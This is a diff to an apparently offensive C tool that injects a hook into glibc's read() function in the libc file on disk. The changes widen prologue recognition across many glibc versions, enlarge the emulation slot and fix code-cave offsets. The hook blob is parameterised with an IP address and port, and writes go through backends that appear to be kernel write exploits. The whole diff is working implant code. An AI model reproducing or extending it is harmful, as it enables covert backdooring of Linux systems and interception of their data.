@@ -86,10 +86,16 @@
 
 enum { BACKEND_DW = 1, BACKEND_AFALG = 2, BACKEND_DIRTYFRAG = 3 };
 enum {
-    PROLOGUE_OLD_CMPB = 0,
-    PROLOGUE_GLIBC243_PUSH_RBP,
-    PROLOGUE_TLS_FS,
+    PROLOGUE_OLD_CMPB = 0,          /* 80 3d disp32 00 : cmpb $0, single_threaded(%rip) */
+    PROLOGUE_GLIBC243_PUSH_RBP,     /* 55 48 63 ff 45 31 c9 : push rbp; movsxd; xor */
+    PROLOGUE_TLS_FS,                /* 64 8b 04 25 ... : mov fs:[disp32] */
+    PROLOGUE_OLD_CMPL,              /* 83 3d disp32 00 : cmpl $0, multiple_threads(%rip) */
+    PROLOGUE_OLD_MULTITHREAD,       /* 48 8d 05 disp32 8b 00 85 c0 : lea; mov; test */
+    PROLOGUE_GLIBC241_SUB,          /* 48 83 ec 10 48 63 ff ... : sub rsp; movsxd; xor... */
+    PROLOGUE_ARCH_FS,               /* push rbp; movsxd; mov rbp,rsp; sub rsp; mov r10,fs; mov eax,[r10+..] */
 };
+
+#define HOOK_EMU_SLOT 40
 
 /* Sentinel constants embedded in hook.S */
 #define SEN_GATE_CMP  0xA1B2C3D4u
@@ -112,6 +118,7 @@ struct layout {
     int hook_len;
     int prologue_kind;
     uint8_t tls_mov[8];
+    uint8_t arch_emu[32];
     uint64_t single_thr_va;
 
     uint64_t cave_va, cave_foff, cave_size;
@@ -135,7 +142,7 @@ struct pcx_backup {
     uint32_t prologue_kind;
     uint32_t blob_len;
     uint32_t backend;
-    uint8_t orig_prologue[16];
+    uint8_t orig_prologue[32];
     uint8_t build_id[32];
     uint32_t build_id_len;
     uint32_t reserved;
@@ -271,20 +278,29 @@ static int find_cave(int fd, const Elf64_Ehdr *eh, const Elf64_Phdr *ph, int nph
     L->text_foff = ph[rx].p_offset;
     L->text_size = ph[rx].p_memsz;
 
-    uint64_t rx_end = ph[rx].p_vaddr + ph[rx].p_memsz;
-    uint64_t start = align_up(rx_end, 16);
-    uint64_t page_end = align_up(rx_end, 4096);
-    uint64_t end = page_end;
+    uint64_t rx_end_va = ph[rx].p_vaddr + ph[rx].p_memsz;
+    uint64_t rx_end_foff = ph[rx].p_offset + ph[rx].p_filesz;
+    uint64_t start_va = align_up(rx_end_va, 16);
+    uint64_t page_end_va = align_up(rx_end_va, 4096);
+    uint64_t end_va = page_end_va;
+    uint64_t cave_foff = ph[rx].p_offset + (start_va - ph[rx].p_vaddr);
+    uint64_t page_end_foff = ph[rx].p_offset + (page_end_va - ph[rx].p_vaddr);
+    uint64_t end_foff = page_end_foff;
     for (int i = 0; i < nph; i++) {
         if (i == rx || ph[i].p_type != PT_LOAD) continue;
-        if (ph[i].p_vaddr > rx_end && ph[i].p_vaddr < end)
-            end = ph[i].p_vaddr;
+        if (ph[i].p_vaddr > rx_end_va && ph[i].p_vaddr < end_va)
+            end_va = ph[i].p_vaddr;
+        if (ph[i].p_offset > rx_end_foff && ph[i].p_offset < end_foff)
+            end_foff = ph[i].p_offset;
     }
-    if (end <= start)
+    uint64_t end_va_from_foff = ph[rx].p_vaddr + (end_foff - ph[rx].p_offset);
+    if (end_va_from_foff < end_va)
+        end_va = end_va_from_foff;
+    if (end_va <= start_va)
         return -1;
-    L->cave_va = start;
-    L->cave_foff = ph[rx].p_offset + (start - ph[rx].p_vaddr);
-    L->cave_size = end - start;
+    L->cave_va = start_va;
+    L->cave_foff = cave_foff;
+    L->cave_size = end_va - start_va;
 
     struct stat st;
     if (fstat(fd, &st) < 0) return -1;
@@ -377,7 +393,7 @@ static int discover_layout(const char *path, struct layout *L)
     }
     L->read_foff = L->text_foff + (L->read_va - L->text_va);
 
-    uint8_t p[16];
+    uint8_t p[32];
     if (pread_full(fd, p, sizeof(p), (off_t)L->read_foff) < 0) return -1;
     int off = 0;
     if (p[0] == 0xf3 && p[1] == 0x0f && p[2] == 0x1e && p[3] == 0xfa) {
@@ -396,6 +412,43 @@ static int discover_layout(const char *path, struct layout *L)
                     (unsigned long long)st_va, (unsigned long long)L->single_thr_va);
             return -1;
         }
+    } else if (p[off] == 0x83 && p[off + 1] == 0x3d && p[off + 6] == 0x00) {
+        /* glibc 2.17 / 2.23: cmpl $0, __libc_multiple_threads(%rip) */
+        L->prologue_kind = PROLOGUE_OLD_CMPL;
+        L->hook_len = off + 7;
+        int32_t disp;
+        memcpy(&disp, p + off + 2, 4);
+        L->single_thr_va = L->read_va + (uint64_t)off + 7 + (int64_t)disp;
+    } else if (p[off] == 0x48 && p[off + 1] == 0x8d && p[off + 2] == 0x05 &&
+               p[off + 7] == 0x8b && p[off + 8] == 0x00 &&
+               p[off + 9] == 0x85 && p[off + 10] == 0xc0) {
+        /* glibc 2.27: lea rax,[rip+multiple_threads]; mov eax,[rax]; test eax,eax */
+        L->prologue_kind = PROLOGUE_OLD_MULTITHREAD;
+        L->hook_len = off + 11;
+        int32_t disp;
+        memcpy(&disp, p + off + 3, 4);
+        L->single_thr_va = L->read_va + (uint64_t)off + 7 + (int64_t)disp;
+    } else if (p[off] == 0x48 && p[off + 1] == 0x83 && p[off + 2] == 0xec &&
+               p[off + 3] == 0x10 && p[off + 4] == 0x48 && p[off + 5] == 0x63 &&
+               p[off + 6] == 0xff && p[off + 7] == 0x45 && p[off + 8] == 0x31 &&
+               p[off + 9] == 0xc9 && p[off + 10] == 0x45 && p[off + 11] == 0x31 &&
+               p[off + 12] == 0xc0 && p[off + 13] == 0x6a && p[off + 14] == 0x00 &&
+               p[off + 15] == 0x31 && p[off + 16] == 0xc9) {
+        /* glibc 2.41+ thin wrapper: sub rsp,0x10; movslq rdi,rdi; xor r9d; xor r8d; push 0; xor ecx */
+        L->prologue_kind = PROLOGUE_GLIBC241_SUB;
+        L->hook_len = off + 17;
+    } else if (p[off] == 0x55 && p[off + 1] == 0x48 && p[off + 2] == 0x63 &&
+               p[off + 3] == 0xff && p[off + 4] == 0x48 && p[off + 5] == 0x89 &&
+               p[off + 6] == 0xe5 && p[off + 7] == 0x48 && p[off + 8] == 0x83 &&
+               p[off + 9] == 0xec && p[off + 10] == 0x10 && p[off + 11] == 0x64 &&
+               p[off + 12] == 0x4c && p[off + 13] == 0x8b && p[off + 14] == 0x14 &&
+               p[off + 15] == 0x25 && p[off + 20] == 0x41 && p[off + 21] == 0x8b &&
+               p[off + 22] == 0x82) {
+        /* newer glibc (2.43+/Arch): push rbp; movsxd; mov rbp,rsp; sub rsp,0x10;
+           mov r10,fs:0x10; mov eax,[r10+disp] */
+        L->prologue_kind = PROLOGUE_ARCH_FS;
+        L->hook_len = off + 27;
+        memcpy(L->arch_emu, p + off, 27);
     } else if (p[off] == 0x55 && p[off + 1] == 0x48 && p[off + 2] == 0x63 &&
                p[off + 3] == 0xff && p[off + 4] == 0x45 && p[off + 5] == 0x31 &&
                p[off + 6] == 0xc9) {
@@ -406,13 +459,15 @@ static int discover_layout(const char *path, struct layout *L)
         L->prologue_kind = PROLOGUE_TLS_FS;
         L->hook_len = off + 8;
         memcpy(L->tls_mov, p + off, 8);
-    } else if (p[0] == 0xE9) {
+    } else if (p[0] == 0xE9 || p[off] == 0xE9) {
         fprintf(stderr, "[-] read() already looks hooked (E9 jmp). Run 'pcx restore' first.\n");
         return -1;
     } else {
         fprintf(stderr, "[-] unrecognised read() prologue: ");
-        for (int i = 0; i < 12; i++) fprintf(stderr, "%02x ", p[i]);
-        fprintf(stderr, "\n    supported: cmpb (glibc 2.36/2.39), push+movsxd+xor (2.43), TLS fs mov (2.31/2.35)\n");
+        for (int i = 0; i < 20; i++) fprintf(stderr, "%02x ", p[i]);
+        fprintf(stderr, "\n    supported: cmpb (2.36/2.39), cmpl multiple_threads (2.17/2.23),\n"
+                        "               lea+test multiple_threads (2.27), TLS fs mov (2.31/2.35),\n"
+                        "               sub-rsp wrapper (2.41+), push+movsxd+xor (2.43)\n");
         return -1;
     }
 
@@ -429,8 +484,12 @@ static const char *prologue_name(int k)
 {
     switch (k) {
     case PROLOGUE_OLD_CMPB: return "cmpb/single_threaded (glibc 2.36/2.39)";
+    case PROLOGUE_OLD_CMPL: return "cmpl/multiple_threads (glibc 2.17/2.23)";
+    case PROLOGUE_OLD_MULTITHREAD: return "lea+test/multiple_threads (glibc 2.27)";
     case PROLOGUE_GLIBC243_PUSH_RBP: return "push-rbp+movsxd+xor (glibc 2.43)";
     case PROLOGUE_TLS_FS: return "TLS fs mov (glibc 2.31/2.35)";
+    case PROLOGUE_GLIBC241_SUB: return "sub-rsp wrapper (glibc 2.41+)";
+    case PROLOGUE_ARCH_FS: return "TLS fs+frame (glibc 2.43+/Arch)";
     }
     return "?";
 }
@@ -880,20 +939,53 @@ static int build_hook_blob(const struct layout *L, uint32_t ip_le, uint16_t port
     d = (int32_t)(L->gate_va - (L->cave_va + o_gmov + 8));
     memcpy(out + o_gmov, &d, 4);
 
-    /* fast path prologue emulation slot starts at o_fcmp - 2 (len 8) */
+    /* fast path prologue emulation slot starts at o_fcmp - 2 (20 bytes) */
     uint32_t slot = o_fcmp - 2;
-    if (slot + 8 > len) return -1;
-    if (L->prologue_kind == PROLOGUE_OLD_CMPB) {
-        /* cmpb $0, single_thr(%rip): 80 3d <disp32> 00 ; RIP = disp_off + 5 */
-        d = (int32_t)(L->single_thr_va - (L->cave_va + o_fcmp + 5));
-        memcpy(out + o_fcmp, &d, 4);
-    } else if (L->prologue_kind == PROLOGUE_GLIBC243_PUSH_RBP) {
+    if (slot + HOOK_EMU_SLOT > len) return -1;
+    memset(out + slot, 0x90, HOOK_EMU_SLOT);
+    switch (L->prologue_kind) {
+    case PROLOGUE_OLD_CMPB: {
+        out[slot] = 0x80; out[slot + 1] = 0x3d;
+        d = (int32_t)(L->single_thr_va - (L->cave_va + slot + 7));
+        memcpy(out + slot + 2, &d, 4);
+        out[slot + 6] = 0x00;
+        break;
+    }
+    case PROLOGUE_OLD_CMPL: {
+        out[slot] = 0x83; out[slot + 1] = 0x3d;
+        d = (int32_t)(L->single_thr_va - (L->cave_va + slot + 7));
+        memcpy(out + slot + 2, &d, 4);
+        out[slot + 6] = 0x00;
+        break;
+    }
+    case PROLOGUE_OLD_MULTITHREAD: {
+        out[slot] = 0x48; out[slot + 1] = 0x8d; out[slot + 2] = 0x05;
+        d = (int32_t)(L->single_thr_va - (L->cave_va + slot + 7));
+        memcpy(out + slot + 3, &d, 4);
+        out[slot + 7] = 0x8b; out[slot + 8] = 0x00;
+        out[slot + 9] = 0x85; out[slot + 10] = 0xc0;
+        break;
+    }
+    case PROLOGUE_GLIBC243_PUSH_RBP: {
         static const uint8_t seq[7] = { 0x55, 0x48, 0x63, 0xff, 0x45, 0x31, 0xc9 };
         memcpy(out + slot, seq, 7);
-        out[slot + 7] = 0x90;
-    } else if (L->prologue_kind == PROLOGUE_TLS_FS) {
+        break;
+    }
+    case PROLOGUE_TLS_FS:
         memcpy(out + slot, L->tls_mov, 8);
-    } else {
+        break;
+    case PROLOGUE_GLIBC241_SUB: {
+        static const uint8_t seq[17] = {
+            0x48, 0x83, 0xec, 0x10, 0x48, 0x63, 0xff, 0x45, 0x31,
+            0xc9, 0x45, 0x31, 0xc0, 0x6a, 0x00, 0x31, 0xc9
+        };
+        memcpy(out + slot, seq, 17);
+        break;
+    }
+    case PROLOGUE_ARCH_FS:
+        memcpy(out + slot, L->arch_emu, 27);
+        break;
+    default:
         return -1;
     }
 
@@ -960,7 +1052,7 @@ static int do_restore(const char *libc_override, const char *want_backend, int f
     g_backend = choose_backend(want_backend);
     if (!g_backend) { fprintf(stderr, "[-] no write backend available for restore\n"); close(fd); return -1; }
 
-    uint8_t curp[16];
+    uint8_t curp[32];
     if (pread_full(fd, curp, sizeof(curp), (off_t)b.read_foff) < 0) { close(fd); return -1; }
     if (memcmp(curp, b.orig_prologue, b.hook_len) == 0) {
         fprintf(stderr, "[*] read() prologue already matches the backup (already restored); removing stale backup\n");
@@ -1538,7 +1630,7 @@ static int cmd_inject(int argc, char **argv)
         gen = 2;
     if (build_hook_blob(&L, ip_le, port_be, gen, blob, sizeof(blob)) < 0) return 1;
 
-    uint8_t orig[16];
+    uint8_t orig[32];
     if (pread_full(L.fd, orig, sizeof(orig), (off_t)L.read_foff) < 0) return 1;
 
     struct pcx_backup bk;
